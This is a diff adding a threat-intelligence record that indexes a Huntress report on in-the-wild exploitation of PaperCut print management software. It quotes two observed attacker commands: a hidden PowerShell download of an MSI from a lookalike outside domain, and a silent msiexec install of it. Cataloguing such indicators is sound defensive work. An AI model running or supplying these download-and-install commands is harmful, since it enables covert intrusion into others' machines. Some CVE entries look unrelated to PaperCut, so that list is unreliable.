@@ -1,0 +1,34 @@
+{
+ "id": "2023-04-21-huntress-critical-vulnerabilities-in-papercut-print-management-software",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Critical Vulnerabilities in PaperCut Print Management Software | Huntress",
+ "url": "https://www.huntress.com/blog/critical-vulnerabilities-in-papercut-print-management-software",
+ "published": "2023-04-21",
+ "summary": "Our team is tracking in-the-wild exploitation of zero-day vulnerabilities against PaperCut MF/NG which allow for unauthenticated remote code execution due to an authentication bypass.",
+ "techniques": [],
+ "cves": [
+  "CVE-2023-27351",
+  "CVE-2023-27350",
+  "CVE-2023-39143",
+  "CVE-2023-34362",
+  "CVE-2025-11371"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c \"powershell.exe -nop -w hidden Invoke-WebRequest 'http://upd488.windowservicecemter.com/download/setup.msi' -OutFile 'setup.msi'\"",
+   "program": "cmd.exe",
+   "section": "4/16/23 Exploitation Seen"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd /c \"msiexec /i setup.msi /qn IntegratorLogin=fimaribahundqf[AT]gmx.com CompanyId=1\"",
+   "program": "cmd.exe",
+   "section": "4/16/23 Exploitation Seen"
+  }
+ ]
+}
